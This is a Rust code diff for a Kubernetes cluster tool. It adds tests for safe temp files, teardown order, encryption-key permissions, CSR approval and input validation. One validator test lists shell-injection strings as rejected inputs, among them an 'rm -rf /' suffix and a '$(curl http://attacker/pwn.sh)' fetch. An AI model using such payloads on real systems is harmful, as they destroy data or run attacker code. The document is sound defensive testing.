-        // to the REMOTE side: `stage_and_install` picks a path of this
-        // operation's own instead of the guessable `/tmp/delonix-kubeadm-config.yaml`.
-        let outcome = stage_and_install(cp1, &tmp, "delonix-kubeadm-config.yaml", |staged| {
-            format!(
-                "mkdir -p /etc/kubernetes && \
-                 mv {staged} /etc/kubernetes/kubeadm-config.yaml && \
-                 kubeadm init --config=/etc/kubernetes/kubeadm-config.yaml --upload-certs"
-            )
-        });
-        let _ = std::fs::remove_file(&tmp);
-        let out = outcome.map_err(|e| Error::Invalid(format!("[{label}] kubeadm init: {e}")))?;
-        return parse_join_info(&out);
-    }
-    let k8s_ver_flag = kubeadm_version_arg(spec.k8s_version.as_deref())
-        .map(|v| format!(" --kubernetes-version={v}"))
-        .unwrap_or_default();
-    let cmd = format!(
-        "kubeadm init --control-plane-endpoint={endpoint} --upload-certs \
-         --cri-socket={DELONIX_CRI_SOCKET} \
-         --pod-network-cidr={} --service-cidr={}{k8s_ver_flag}",
-        spec.pod_subnet, spec.service_subnet
-    );
-    let out = remote::ssh_run(cp1, &cmd)
-        .map_err(|e| Error::Invalid(format!("[{label}] kubeadm init: {e}")))?;
+    let yaml = kubeadm_config::render_init_config(&init_cfg)?;
+    // `write_private_temp`, not `fs::write` to a pid-derived name: `/tmp` is
+    // world-writable and the name was guessable, so another local user could
+    // pre-plant a symlink there and redirect the write, or simply read the
+    // cluster's init configuration while it sat at the ambient umask.
+    let tmp = delonix_state::write_private_temp("delonix-kubeadm-config.yaml", yaml.as_bytes())
+        .map_err(|e| {
+            Error::Invalid(format!(
+                "{}: {e}",
+                super::po::t("writing local kubeadm-config.yaml")
+            ))
+        })?;
+    // Same reasoning as the local `write_private_temp` right above, applied
+    // to the REMOTE side: `stage_and_install` picks a path of this
+    // operation's own instead of the guessable `/tmp/delonix-kubeadm-config.yaml`.
+    let outcome = stage_and_install(cp1, &tmp, "delonix-kubeadm-config.yaml", |staged| {
+        format!(
+            "mkdir -p /etc/kubernetes && \
+             mv {staged} /etc/kubernetes/kubeadm-config.yaml && \
+             kubeadm init --config=/etc/kubernetes/kubeadm-config.yaml --upload-certs"
+        )
+    });
+    let _ = std::fs::remove_file(&tmp);
+    let out = outcome.map_err(|e| Error::Invalid(format!("[{label}] kubeadm init: {e}")))?;
     parse_join_info(&out)
 }
 
@@ -5563,6 +6748,27 @@ mod tests {
     /// a literal, so this very assertion contains it; scanning the whole file
     /// would make the test match itself and fail forever, which is the trap the
     /// libvirt provider's own source-scanning test documents.
+    /// The three answers mean three different things to `kubeadm_init`, and
+    /// the only thing that says which is which is this conversion. Asserted
+    /// because a swap compiles: `Broken` arriving as `Ready` is exactly the
+    /// bug `ControlPlaneState` was introduced to close, and nothing else in
+    /// the file would notice.
+    #[test]
+    fn a_probe_result_keeps_its_meaning_when_renamed_for_the_control_plane() {
+        assert_eq!(
+            ControlPlaneState::from(PriorKubeadm::Fresh),
+            ControlPlaneState::Fresh
+        );
+        assert_eq!(
+            ControlPlaneState::from(PriorKubeadm::Healthy),
+            ControlPlaneState::Ready
+        );
+        assert_eq!(
+            ControlPlaneState::from(PriorKubeadm::Broken),
+            ControlPlaneState::Dirty
+        );
+    }
+
     #[test]
     fn a_prior_kubeadm_is_judged_by_its_health_not_its_file() {
         let none = std::time::Duration::ZERO;
@@ -6497,6 +7703,490 @@ kubeadm join 10.0.0.10:6443 --token abcdef.0123456789abcdef \\
         assert!(!valid_version(""));
     }
 
+    /// A three-control-plane, two-worker cluster, to assert the teardown order
+    /// on the only shape where getting it wrong costs anything: with ONE
+    /// control plane there is no quorum to lose.
+    fn spec_ssh_3cp_2w() -> ClusterSpec {
+        fn h(name: &str) -> HostSpec {
+            HostSpec {
+                ip: format!("10.0.0.{}", name.len()),
+                hostname: Some(name.to_string()),
+            }
+        }
+        ClusterSpec {
+            mode: "ssh".into(),
+            control_plane: NodesSpec {
+                replicas: None,
+                hosts: vec![h("cp1"), h("cp2"), h("cp3")],
+            },
+            workers: NodesSpec {
+                replicas: None,
+                hosts: vec![h("w1"), h("w2")],
+            },
+            ..Default::default()
+        }
+    }
+
+    /// The whole reason `reset_order` exists: the leader is reset LAST.
+    ///
+    /// Asserted by POSITION, not by "the list contains cp1": a teardown that
+    /// visited cp1 first would also contain it. `last()` is the claim.
+    #[test]
+    fn the_control_plane_leader_is_torn_down_last_and_the_workers_first() {
+        let spec = spec_ssh_3cp_2w();
+        let order: Vec<String> = reset_order(&spec).iter().map(|h| h.label()).collect();
+        assert_eq!(
+            order,
+            ["w1", "w2", "cp2", "cp3", "cp1"],
+            "order was {order:?}"
+        );
+        // Said again as the two invariants, so a future reshuffle that keeps
+        // the set but loses the point fails with the reason visible.
+        assert_eq!(order.last().unwrap(), "cp1", "the etcd leader must be last");
+        assert_eq!(order.first().unwrap(), "w1", "workers must come first");
+    }
+
+    /// No host may be visited twice (`kubeadm reset` on an already-reset host
+    /// exits non-zero, so a duplicate would be reported as a host that did not
+    /// come clean) and none may be skipped (a host left half-joined is exactly
+    /// the state this command exists to clear).
+    #[test]
+    fn every_host_is_reset_exactly_once() {
+        let spec = spec_ssh_3cp_2w();
+        let order: Vec<String> = reset_order(&spec).iter().map(|h| h.label()).collect();
+        let mut sorted = order.clone();
+        sorted.sort();
+        sorted.dedup();
+        assert_eq!(sorted.len(), order.len(), "a host repeats: {order:?}");
+        assert_eq!(
+            sorted.len(),
+            spec.control_plane.hosts.len() + spec.workers.hosts.len(),
+            "a host is missing: {order:?}"
+        );
+    }
+
+    /// A single-node cluster is the common `mode: ssh` shape, and `skip(1)`
+    /// plus `first()` is the kind of expression that silently yields an empty
+    /// list for it — which would be a reset that reports success having reset
+    /// nothing at all.
+    #[test]
+    fn a_single_control_plane_cluster_still_resets_its_one_host() {
+        let order: Vec<String> = reset_order(&spec_ssh_1cp())
+            .iter()
+            .map(|h| h.label())
+            .collect();
+        assert_eq!(order, ["10.0.0.1"]);
+    }
+
+    /// The four things `kubeadm reset` documents that it leaves behind. If one
+    /// is dropped from the command, the NEXT `kubeadm init` on that host fails
+    /// at preflight, which is the failure this whole phase exists to remove.
+    #[test]
+    fn the_teardown_cleans_what_kubeadm_reset_leaves_behind() {
+        let cmd = reset_host_command();
+        for fragment in [
+            "kubeadm reset -f",
+            "--cleanup-tmp-dir",
+            "iptables -F",
+            "iptables -t nat -F",
+            "ipvsadm -C",
+            "/etc/cni/net.d",
+            ".kube",
+        ] {
+            assert!(
+                cmd.contains(fragment),
+                "teardown without `{fragment}`: {cmd}"
+            );
+        }
+    }
+
+    /// `kubeadm reset` failing is the SIGNAL, so it must not be swallowed;
+    /// everything after it is best-effort and must be.
+    ///
+    /// Asserted on the first clause by position rather than by searching the
+    /// whole string, because `|| true` appears later in the same command and a
+    /// `contains` check would be satisfied by those.
+    #[test]
+    fn only_the_cleanup_is_best_effort_never_the_reset_itself() {
+        let cmd = reset_host_command();
+        let first = cmd.split("; ").next().unwrap();
+        assert!(
+            first.starts_with("kubeadm reset"),
+            "the reset must come first, got `{first}`"
+        );
+        assert!(
+            !first.contains("|| true"),
+            "a failed `kubeadm reset` would be reported as success: `{first}`"
+        );
+        // Every OTHER clause tolerates absence (no ipvsadm installed, no
+        // /etc/cni/net.d) — one that does not would turn a clean host into a
+        // reported failure. `rc=$?` and `exit $rc` are the status plumbing, not
+        // cleanups, and are what the test below actually exercises.
+        for clause in cmd.split("; ").skip(1) {
+            if clause.starts_with("rc=") || clause.starts_with("exit ") {
+                continue;
+            }
+            assert!(
+                clause.contains("|| true"),
+                "cleanup clause `{clause}` is not best-effort"
+            );
+        }
+    }
+
+    /// The defect the string-shape test above could NOT see, so this one runs
+    /// the command in a real shell.
+    ///
+    /// The first version of `reset_host_command` joined everything with
+    /// `&& … || true`. Every assertion about its shape passed, and the command
+    /// still exited 0 when `kubeadm reset` failed, because `&&` and `||` are
+    /// equal-precedence and left-associative: the status of
+    /// `false && a || true && b` is `b`'s. Only executing it shows that.
+    ///
+    /// SAFE to run here: `env -i` empties the environment and PATH points at a
+    /// directory holding nothing but stubs, so `iptables`, `ipvsadm` and even
+    /// `rm` are the stubs and not the host's — this test cannot flush a
+    /// firewall or delete a directory. It fails loudly if a stub is missing,
+    /// since `sh` then finds no command at all.
+    #[test]
+    fn a_failed_kubeadm_reset_is_not_hidden_by_the_cleanups_exit_status() {
+        use std::os::unix::fs::PermissionsExt as _;
+        let dir = tempfile::tempdir().unwrap();
+        let bin = dir.path().join("bin");
+        std::fs::create_dir_all(&bin).unwrap();
+        // `kubeadm` exits with whatever the test asks; every other binary the
+        // command names FAILS, to prove the cleanups cannot change the verdict
+        // in either direction.
+        let stub = |name: &str, code: i32| {
+            let p = bin.join(name);
+            std::fs::write(&p, format!("#!/bin/sh\nexit {code}\n")).unwrap();
+            std::fs::set_permissions(&p, std::fs::Permissions::from_mode(0o755)).unwrap();
+        };
+        for name in ["iptables", "ipvsadm", "rm"] {
+            stub(name, 1);
+        }
+        let cmd = reset_host_command();
+        for reset_code in [0, 7] {
+            stub("kubeadm", reset_code);
+            let out = std::process::Command::new("env")
+                .args(["-i", &format!("PATH={}", bin.display())])
+                .arg(format!("HOME={}", dir.path().display()))
+                // `/bin/sh` by absolute path: PATH holds ONLY the stub
+                // directory, so `env` could not find a shell on it either.
+                .args(["/bin/sh", "-c", &cmd])
+                .output()
+                .expect("sh");
+            assert_eq!(
+                out.status.code(),
+                Some(reset_code),
+                "`kubeadm reset` exited {reset_code} and the teardown reported {:?} \
+                 — stderr: {}",
+                out.status.code(),
+                String::from_utf8_lossy(&out.stderr)
+            );
+        }
+    }
+
+    /// One pending kubelet-serving CSR per node, plus the lines a real cluster
+    /// also has, so the filter is exercised against its actual input and not
+    /// against a best case.
+    ///
+    /// Columns: name, signer, username, condition types — the order
+    /// `CSR_COLUMNS` asks `kubectl` for.
+    /// The decision that cannot be got wrong twice: whether cp1 already holds
+    /// a key.
+    ///
+    /// A wrong «yes» keeps a file the API server will reject and the control
+    /// plane does not start — loud, and recoverable. A wrong «no» generates a
+    /// fresh key for a cluster whose etcd is full of Secrets encrypted under
+    /// the old one, and those Secrets are gone: the API server can no longer
+    /// decrypt them and no backup of the key exists anywhere, because the key
+    /// only ever lived in that file. So the check PARSES and walks to the key
+    /// rather than grepping for the kind.
+    #[test]
+    fn a_file_counts_as_a_key_only_when_it_actually_holds_one() {
+        let real =
+            super::super::kubeadm_config::render_encryption_config("delonix-key-1", "c2VjcmV0")
+                .unwrap();
+        assert!(
+            holds_an_encryption_key(&real),
+            "the document this engine itself renders must count:\n{real}"
+        );
+
+        for (why, text) in [
+            ("an empty file", String::new()),
+            (
+                "a file that only MENTIONS the kind",
+                "# kind: EncryptionConfiguration\n".to_string(),
+            ),
+            (
+                "a different document of the right shape",
+                super::super::kubeadm_config::render_audit_policy().unwrap(),
+            ),
+            (
+                "a truncated write — valid prefix, invalid YAML",
+                real.lines().take(4).collect::<Vec<_>>().join("\n") + "\n  providers:\n  - sec",
+            ),
+            ("a configuration with no provider but identity", {
+                // A raw literal, flush left: the indentation IS the YAML.
+                let text = r#"apiVersion: apiserver.config.k8s.io/v1
+kind: EncryptionConfiguration
+resources:
+- resources:
+  - secrets
+  providers:
+  - identity: {}
+"#;
+                text.to_string()
+            }),
+            ("a secretbox provider whose key is blank", {
+                let text = r#"apiVersion: apiserver.config.k8s.io/v1
+kind: EncryptionConfiguration
+resources:
+- resources:
+  - secrets
+  providers:
+  - secretbox:
+      keys:
+      - name: delonix-key-1
+        secret: "   "
+"#;
+                text.to_string()
+            }),
+        ] {
+            assert!(
+                !holds_an_encryption_key(&text),
+                "{why} must NOT count as a key — generating a new one is the \
+                 unrecoverable direction:\n{text}"
+            );
+        }
+    }
+
+    /// Two calls never agree, and the key is the length secretbox requires.
+    ///
+    /// A key that is not 32 bytes is rejected by the API server at startup; a
+    /// key that repeats is not a key. `/dev/urandom` makes both impossible,
+    /// which is exactly why there is no fallback to anything else.
+    #[test]
+    fn every_encryption_key_is_fresh_and_the_right_length() {
+        use base64::Engine;
+        let a = new_encryption_key().unwrap();
+        let b = new_encryption_key().unwrap();
+        assert_ne!(a, b, "two keys from /dev/urandom agreed");
+        for key in [&a, &b] {
+            let raw = base64::engine::general_purpose::STANDARD
+                .decode(key)
+                .unwrap_or_else(|e| panic!("{key} is not standard base64: {e}"));
+            // 32 written out, NOT `ENCRYPTION_KEY_BYTES`. The length is the
+            // API's requirement and not ours — «Each key has to be 32 bytes
+            // long» — so asserting against our own constant would let the
+            // code and the test move together and prove nothing, which is
+            // exactly how a mutant slipped through in phase 5.
+            assert_eq!(raw.len(), 32, "secretbox wants 32 bytes, got {}", raw.len());
+        }
+    }
+
+    /// The modes, read out of the script that sets them.
+    ///
+    /// The encryption key is the one file on a control-plane node whose
+    /// readability by a non-root local user hands over every Secret in the
+    /// cluster, so its mode and its directory's mode are the whole point of
+    /// the script. `install -d` and not `mkdir -p`: `mkdir -p` leaves an
+    /// ALREADY EXISTING directory's mode exactly as it was, so a second apply
+    /// onto a node where something had created a world-readable
+    /// `/etc/kubernetes/enc` would never fix it.
+    #[test]
+    fn the_encryption_key_lands_where_only_root_can_read_it() {
+        let script = security_files_install_script("/tmp/stage-xyz");
+        let enc = super::super::kubeadm_config::ENCRYPTION_CONFIG_PATH;
+        let enc_dir = super::super::kubeadm_config::ENCRYPTION_CONFIG_DIR;
+        assert!(
+            script.contains(&format!(
+                "install -m 0600 /tmp/stage-xyz/encryption-config.yaml {enc}"
+            )),
+            "the key must be installed 0600:\n{script}"
+        );
+        assert!(
+            script.contains(&format!("install -d -m 0700 {enc_dir} ")),
+            "its directory must be 0700, and by `install -d` so an existing \
+             one is corrected too:\n{script}"
+        );
+        assert!(
+            !script.contains("mkdir"),
+            "mkdir -p would not fix the mode of a directory that already \
+             exists:\n{script}"
+        );
+        // Every step is joined by `&&` and the script does not end in a
+        // swallow: `kubeadm reset` already shipped once behind a chain
+        // finishing in `|| true`, which reported a clean host for a failure.
+        assert!(
+            !script.contains("|| true"),
+            "a failed install must not read as success:\n{script}"
+        );
+        assert!(
+            !script.contains("set -e"),
+            "`set -e` here exits the shell before `staged_install_script`'s \
+             `rm -rf` cleanup runs:\n{script}"
+        );
+        // The audit log directory is created by the script as well as by the
+        // mount's `DirectoryOrCreate`: the kubelet's version would be
+        // root-owned 0755, and an audit log any local user can read is the
+        // one thing the security checklist says about audit logs («protected
+        // from general access»).
+        assert!(
+            script.contains(&format!(
+                "install -d -m 0700 {}",
+                super::super::kubeadm_config::AUDIT_LOG_DIR
+            )),
+            "{script}"
+        );
+    }
+
+    /// Each of the three files is installed, from the staging directory it was
+    /// uploaded to, to the path the API server flags name. A file staged and
+    /// never installed is a flag pointing at nothing.
+    #[test]
+    fn all_three_security_files_reach_the_paths_the_flags_name() {
+        let script = security_files_install_script("/tmp/stage-xyz");
+        for (staged, dest) in [
+            (
+                "encryption-config.yaml",
+                super::super::kubeadm_config::ENCRYPTION_CONFIG_PATH,
+            ),
+            (
+                "admission-control.yaml",
+                super::super::kubeadm_config::ADMISSION_CONFIG_PATH,
+            ),
+            (
+                "audit-policy.yaml",
+                super::super::kubeadm_config::AUDIT_POLICY_PATH,
+            ),
+        ] {
+            assert!(
+                script.contains(&format!("/tmp/stage-xyz/{staged} {dest}")),
+                "{staged} is not installed to {dest}:\n{script}"
+            );
+        }
+    }
+
+    fn csr_listing() -> String {
+        [
+            // What we are here for: two of our nodes, pending.
+            "csr-cp1\tkubernetes.io/kubelet-serving\tsystem:node:cp1\t",
+            "csr-w1\tkubernetes.io/kubelet-serving\tsystem:node:w1\t",
+            // Already approved — nothing to do, and re-approving would make
+            // the apply report work it did not do.
+            "csr-cp1-old\tkubernetes.io/kubelet-serving\tsystem:node:cp1\tApproved Issued",
+            // A CLIENT certificate, not a serving one: a different signer, a
+            // different blast radius, never ours to approve.
+            "csr-boot\tkubernetes.io/kube-apiserver-client-kubelet\tsystem:bootstrap:abcdef\t",
+            // The SAME case but wearing one of our node identities, which is
+            // what kubelet client-certificate ROTATION actually files: signer
+            // `…client-kubelet`, username `system:node:cp1`, pending. Added
+            // because mutation testing showed the signer check was unguarded
+            // without it — every other refusable line here is also refused by
+            // the username, so dropping the signer condition changed nothing
+            // and the test still passed. This line is the only one that makes
+            // the signer condition load-bearing.
+            "csr-cp1-client\tkubernetes.io/kube-apiserver-client-kubelet\tsystem:node:cp1\t",
+            // A serving CSR from a node this cluster does not have. THE case
+            // the core approver refuses to handle and the reason this function
+            // takes a node list at all.
+            "csr-intruder\tkubernetes.io/kubelet-serving\tsystem:node:not-ours\t",
+            // A human or a controller asking for a serving cert: not a node
+            // identity, so not matched by the `system:node:` prefix.
+            "csr-human\tkubernetes.io/kubelet-serving\tkubernetes-admin\t",
+        ]
+        .join("\n")
+    }
+
+    #[test]
+    fn only_pending_serving_csrs_of_this_clusters_own_nodes_are_approved() {
+        let nodes = ["cp1".to_string(), "w1".to_string()];
+        let approved = csrs_to_approve(&csr_listing(), &nodes);
+        assert_eq!(approved, ["csr-cp1", "csr-w1"], "approved {approved:?}");
+    }
+
+    /// Each refusal named on its own, so a regression says WHICH property
+    /// broke instead of only that the list changed.
+    #[test]
+    fn each_kind_of_csr_this_must_not_approve_is_refused_for_its_own_reason() {
+        let nodes = ["cp1".to_string(), "w1".to_string()];
+        let approved = csrs_to_approve(&csr_listing(), &nodes);
+        for (name, why) in [
+            ("csr-cp1-old", "already has a condition — it is not pending"),
+            ("csr-boot", "is a client certificate, a different signer"),
+            (
+                "csr-cp1-client",
+                "is a client certificate too, from one of OUR nodes — the \
+                 username passes and only the signer refuses it",
+            ),
+            (
+                "csr-intruder",
+                "belongs to a node this cluster never registered",
+            ),
+            ("csr-human", "is not a `system:node:` identity at all"),
+        ] {
+            assert!(
+                !approved.contains(&name.to_string()),
+                "approved `{name}`, which {why}: {approved:?}"
+            );
+        }
+    }
+
+    /// The node name must match EXACTLY, not by prefix or substring.
+    ///
+    /// `system:node:cp1-evil` contains `cp1`, and `cp1` is a prefix of it. A
+    /// filter written with `contains` or `starts_with` — the natural way to
+    /// write this — would hand a serving certificate to a node of a name this
+    /// cluster never registered, which is the one mistake here with a real
+    /// security cost.
+    #[test]
+    fn a_node_name_that_merely_contains_ours_is_not_ours() {
+        let nodes = ["cp1".to_string()];
+        for impostor in [
+            "system:node:cp1-evil",
+            "system:node:evil-cp1",
+            "system:node:cp10",
+            "system:node:CP1",
+            "system:node:",
+            "system:node:cp1.evil.example",
+        ] {
+            let line = format!("csr-x\tkubernetes.io/kubelet-serving\t{impostor}\t");
+            assert!(
+                csrs_to_approve(&line, &nodes).is_empty(),
+                "approved a CSR from `{impostor}` for a cluster holding only cp1"
+            );
+        }
+        // And the real one still is, so the test above is not passing by
+        // refusing everything.
+        let line = "csr-x\tkubernetes.io/kubelet-serving\tsystem:node:cp1\t";
+        assert_eq!(csrs_to_approve(line, &nodes), ["csr-x"]);
+    }
+
+    /// An empty node list approves NOTHING. `registered_node_names` returns
+    /// empty on any failure — an unreachable API server, a `kubectl` that
+    /// changed its output — and that has to be the safe direction, because the
+    /// alternative is approving on no evidence.
+    #[test]
+    fn with_no_known_nodes_nothing_is_approved() {
+        assert!(csrs_to_approve(&csr_listing(), &[]).is_empty());
+    }
+
+    /// `{.status.conditions[*].type}` renders NOTHING for a pending CSR, so
+    /// the trailing tab may be absent and the line has three columns, not
+    /// four. A parser that required four would approve nothing at all — the
+    /// failure would look exactly like «there was nothing to approve».
+    #[test]
+    fn a_pending_csr_whose_condition_column_is_missing_entirely_is_still_pending() {
+        let nodes = ["cp1".to_string()];
+        let without_trailing_tab = "csr-cp1\tkubernetes.io/kubelet-serving\tsystem:node:cp1";
+        assert_eq!(
+            csrs_to_approve(without_trailing_tab, &nodes),
+            ["csr-cp1"],
+            "a three-column pending line was read as not pending"
+        );
+    }
+
     /// A minimal and VALID `ClusterSpec` in `mode: ssh` (1 control-plane), so
     /// each `validate` test only has to override the field it is exercising.
     fn spec_ssh_1cp() -> ClusterSpec {
@@ -6862,6 +8552,401 @@ workers:
         assert_eq!(doc.metadata.name, "only");
     }
 
+    /// `valid_cidr` is a parser now, and these are the exact strings the audit
+    /// named as passing it.
+    ///
+    /// The old one was a character-set check — digits, `.` and `/` — which is
+    /// a real shell-injection defence and was never the problem. The problem
+    /// was that it answered a different question from the one its own error
+    /// message asked («CIDR format expected»), so a manifest with
+    /// `podSubnet: "1"` was accepted here and failed later, on a host, from
+    /// kubeadm, after machines existed.
+    #[test]
+    fn valid_cidr_rejects_everything_the_audit_found_it_accepting() {
+        for bad in [
+            "1",
+            "1.2.3.4",
+            "....///",
+            "10.244.0.0/99",
+            "10.244.0.0/",
+            "/16",
+            "256.0.0.0/8",
+        ] {
+            assert!(!valid_cidr(bad), "{bad:?} is not a CIDR");
+        }
+        for good in [
+            "10.244.0.0/16",
+            "10.96.0.0/12",
+            "0.0.0.0/0",
+            "192.168.1.0/24",
+        ] {
+            assert!(valid_cidr(good), "{good:?} is a CIDR");
+        }
+        // The shell-injection defence it was written for, unchanged.
+        for evil in [
+            "10.244.0.0/16; rm -rf /",
+            "$(curl http://attacker/pwn.sh)",
+            "`whoami`",
+            "10.244.0.0/16 && reboot",
+            "",
+        ] {
+            assert!(!valid_cidr(evil), "{evil:?} must stay rejected");
+        }
+        // IPv6 stays rejected, as the charset already rejected it. A real
+        // limit of this engine's cluster CIDRs, stated rather than discovered.
+        assert!(!valid_cidr("fd00::/48"));
+    }
+
+    /// An even number of control planes above one is refused — with the
+    /// DEFAULT etcd mode, which is the whole finding.
+    ///
+    /// Stacked etcd makes every control plane an etcd member, so an even
+    /// count is an even-sized etcd cluster: it tolerates exactly as many
+    /// failures as the odd count below it, at the price of one more machine
+    /// and a larger quorum to keep alive. At 2 that tolerance is zero, and so
+    /// strictly worse than the single node the second machine was meant to
+    /// improve on. The parity rule already existed 40 lines away for
+    /// `etcd.hosts`; it had simply never been applied to the case where the
+    /// members are implied by a count instead of written down as hosts.
+    #[test]
+    fn an_even_number_of_stacked_control_planes_is_refused() {
+        let spec_with = |replicas: u32, etcd_mode: &str| ClusterSpec {
+            mode: "vm".to_string(),
+            control_plane: NodesSpec {
+                replicas: Some(replicas),
+                hosts: vec![],
+            },
+            control_plane_endpoint: Some("10.0.0.9:6443".to_string()),
+            etcd: EtcdSpec {
+                mode: etcd_mode.to_string(),
+                ..Default::default()
+            },
+            ..Default::default()
+        };
+        // (count, quorum, failures it tolerates, the odd count that tolerates
+        // the same). Written out, because the arithmetic in the message is the
+        // argument: an earlier version said «ZERO failures» for every even
+        // count, which is true of 2 and false of 4.
+        for (even, quorum, tolerates, same_as) in [(2u32, 2, 0, 1), (4, 3, 1, 3)] {
+            let err = validate(&spec_with(even, "stacked")).expect_err("must refuse");
+            let text = err.to_string();
+            for expected in [
+                "stacked etcd".to_string(),
+                format!("quorum {quorum}"),
+                format!("tolerate {tolerates} failure(s)"),
+                format!("as many as {same_as} would"),
+            ] {
+                assert!(
+                    text.contains(&expected),
+                    "the refusal for {even} must say {expected:?}: {text}"
+                );
+            }
+        }
+        for odd in [1u32, 3, 5] {
+            // Odd is fine, and 1 stays fine: dev/test with no HA is a
+            // supported shape, not a mistake.
+            assert!(
+                validate(&spec_with(odd, "stacked")).is_ok(),
+                "{odd} control planes must be accepted"
+            );
+        }
+    }
+
+    /// The rule is keyed on STACKED etcd, and this is what makes that
+    /// load-bearing: with an external etcd cluster the control planes hold no
+    /// quorum of their own, so two of them are a perfectly good HA pair and
+    /// refusing them would be inventing a rule Kubernetes does not have.
+    /// The B7 refusal, driven from the YAML a user actually writes.
+    ///
+    /// `validate` is reached from the CLI only through `cluster apply` and
+    /// `cluster upgrade`, both of which go on to touch machines; so the
+    /// end-to-end measurement is made here instead, over the REAL loader —
+    /// `manifest::load_str` + `single_cluster_doc` + `validate` — which is
+    /// every step `apply_one` takes before it dispatches on the mode. A
+    /// struct-literal fixture cannot show that `etcd:` with no `mode:` key
+    /// defaults to `stacked`, and that default is half of this finding: the
+    /// manifest that trips the rule is the one that says nothing about etcd.
+    #[test]
+    fn the_even_control_plane_refusal_from_the_manifest_a_user_writes() {
+        // Flush-left raw strings, because YAML is indentation and a `\`
+        // line continuation eats the indentation of the line after it — which
+        // is how the first draft of this fixture produced a manifest that
+        // would not parse.
+        let manifest = |name: &str, cps: &[&str], etcd: &str| {
+            let hosts: String = cps
+                .iter()
+                .map(|a| format!("      - address: {a}\n"))
+                .collect();
+            format!(
+                r#"apiVersion: cluster.delonix.io/v1beta1
+kind: KubernetesCluster
+metadata:
+  name: {name}
+spec:
+  mode: ssh
+  k8sVersion: "1.34"
+  podSubnet: 10.244.0.0/16
+  serviceSubnet: 10.96.0.0/12
+  cni: none
+  controlPlaneEndpoint: "k8s-api.example.com:6443"
+  controlPlane:
+    hosts:
+{hosts}  workers:
+    hosts:
+      - address: 10.0.0.21
+  ssh:
+    user: delonix
+    keyPath: ~/.ssh/id_ed25519
+{etcd}"#
+            )
+        };
+        let verdict = |text: &str| -> std::result::Result<(), String> {
+            let docs = manifest::load_str(text, "b7.yaml").expect("the manifest parses");
+            let (_, spec) = single_cluster_doc(&docs).expect("one cluster document");
+            validate(&spec).map_err(|e| e.to_string())
+        };
+
+        let stacked = "  etcd:\n    mode: stacked\n";
+        let silent = ""; // no `etcd:` at all — the default, and the real case
+        let external = r#"  etcd:
+    mode: external
+    hosts:
+      - address: 10.0.0.31
+      - address: 10.0.0.32
+      - address: 10.0.0.33
+"#;
+
+        // 1 — accepted: dev/test, no HA claimed.
+        assert!(verdict(&manifest("um", &["10.0.0.11"], silent)).is_ok());
+        // 2 — REFUSED, both when etcd is named and when it is left out.
+        for (what, etcd) in [("named", stacked), ("defaulted", silent)] {
+            let err = verdict(&manifest("par", &["10.0.0.11", "10.0.0.12"], etcd)).unwrap_err();
+            assert!(
+                err.contains("quorum 2") && err.contains("tolerate 0 failure"),
+                "2 control planes with {what} stacked etcd must be refused, got: {err}"
+            );
+        }
+        // 3 — accepted.
+        assert!(verdict(&manifest(
+            "tres",
+            &["10.0.0.11", "10.0.0.12", "10.0.0.13"],
+            silent
+        ))
+        .is_ok());
+        // 4 — REFUSED, and the message names the quorum THIS count gives, not
+        // a constant: 4 members, quorum 3.
+        let err = verdict(&manifest(
+            "quatro",
+            &["10.0.0.11", "10.0.0.12", "10.0.0.13", "10.0.0.14"],
+            silent,
+        ))
+        .unwrap_err();
+        // And the tolerance is the one THIS count really has. The first
+        // version of this message said «tolerate ZERO failures» for every even
+        // count, which is true of 2 and false of 4: four members with quorum 3
+        // tolerate ONE. Found by rendering the message and reading it, not by
+        // any test — so the test now pins the arithmetic for a count where the
+        // wrong answer and the right one differ.
+        assert!(
+            err.contains("4 nodes")
+                && err.contains("quorum 3")
+                && err.contains("tolerate 1 failure(s)")
+                && err.contains("as many as 3 would"),
+            "{err}"
+        );
+        // 2 with a 3-member external etcd — accepted: the control planes are
+        // not the etcd members, so the parity that matters is the hosts', and
+        // that rule already existed.
+        assert!(verdict(&manifest(
+            "par-externo",
+            &["10.0.0.11", "10.0.0.12"],
+            external
+        ))
+        .is_ok());
+    }
+
+    #[test]
+    fn two_control_planes_are_fine_when_etcd_is_external() {
+        let spec = ClusterSpec {
+            mode: "ssh".to_string(),
+            control_plane: NodesSpec {
+                replicas: None,
+                hosts: vec![host("cp1"), host("cp2")],
+            },
+            control_plane_endpoint: Some("10.0.0.9:6443".to_string()),
+            etcd: EtcdSpec {
+                mode: "external".to_string(),
+                hosts: vec![host("e1"), host("e2"), host("e3")],
+            },
+            ..Default::default()
+        };
+        assert!(
+            validate(&spec).is_ok(),
+            "{:?}",
+            validate(&spec).err().map(|e| e.to_string())
+        );
+    }
+
+    fn ident(hostname: &str, macs: &[&str], uuid: &str) -> NodeIdentity {
+        NodeIdentity {
+            hostname: hostname.to_string(),
+            macs: macs.iter().map(|m| m.to_string()).collect(),
+            product_uuid: uuid.to_string(),
+        }
+    }
+
+    /// The node's own report, parsed.
+    #[test]
+    fn a_nodes_identity_is_read_out_of_its_own_report() {
+        let id = parse_node_identity(
+            "Welcome to Ubuntu 24.04 LTS\n\
+             hostname=cp1\n\
+             mac=52:54:00:AB:CD:01\n\
+             mac=00:00:00:00:00:00\n\
+             mac=\n\
+             product_uuid=9e8b2388-6f50-4509-aa53-4c848d479677\n",
+        );
+        assert_eq!(id.hostname, "cp1");
+        // Lower-cased, so two nodes reporting the same address in different
+        // case are the duplicate they are.
+        assert_eq!(id.macs, vec!["52:54:00:ab:cd:01".to_string()]);
+        assert_eq!(id.product_uuid, "9e8b2388-6f50-4509-aa53-4c848d479677");
+        // An all-zero address is what an interface without a real one reports,
+        // and two nodes both reporting it are not two nodes sharing an
+        // identity — dropping it here is what stops every pair of nodes from
+        // looking like a collision.
+        let zeros = parse_node_identity("hostname=w1\nmac=00:00:00:00:00:00\nproduct_uuid=\n");
+        assert!(zeros.macs.is_empty(), "{:?}", zeros.macs);
+        assert!(zeros.product_uuid.is_empty());
+    }
+
+    /// Each of the three dimensions refuses on its own, and the message says
+    /// WHICH — they have different causes and different fixes.
+    #[test]
+    fn each_shared_identity_is_refused_and_named() {
+        for (what, nodes) in [
+            (
+                "hostname",
+                vec![
+                    (
+                        "cp1".to_string(),
+                        ident("node", &["aa:00:00:00:00:01"], "u1"),
+                    ),
+                    (
+                        "cp2".to_string(),
+                        ident("node", &["aa:00:00:00:00:02"], "u2"),
+                    ),
+                ],
+            ),
+            (
+                "product_uuid",
+                vec![
+                    (
+                        "cp1".to_string(),
+                        ident("a", &["aa:00:00:00:00:01"], "same"),
+                    ),
+                    (
+                        "cp2".to_string(),
+                        ident("b", &["aa:00:00:00:00:02"], "same"),
+                    ),
